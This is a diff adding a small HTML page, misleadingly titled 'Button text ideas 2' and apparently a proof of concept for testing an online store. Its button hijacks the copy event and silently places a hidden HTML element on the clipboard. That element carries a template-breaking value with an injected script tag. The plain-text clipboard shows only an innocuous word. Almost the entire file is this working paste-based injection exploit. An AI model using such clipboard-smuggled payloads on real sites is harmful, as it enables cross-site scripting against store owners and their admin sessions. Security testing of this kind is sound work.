@@ -1,0 +1,11 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>Button text ideas 2</title>
+<h1>Button text ideas 2</h1><p>Security test on our own store. Copies a prepared value to the clipboard.</p>
+<button id="b3">token</button><p id="s">nothing copied</p>
+<script>
+const tv='product.title }}<script>alert(document.domain)<\/script>{{ shop.name';
+const html='zqtok <shopify-token value="'+encodeURIComponent(tv)+'"></shopify-token> end';
+let on=false;
+document.addEventListener('copy',e=>{if(!on)return;on=false;e.preventDefault();e.clipboardData.setData('text/html',html);e.clipboardData.setData('text/plain','zqtok');document.getElementById('s').textContent='copied b3'});
+document.getElementById('b3').onclick=()=>{on=true;const t=document.createRange();t.selectNodeContents(document.querySelector('h1'));getSelection().removeAllRanges();getSelection().addRange(t);document.execCommand('copy')};
+</script>
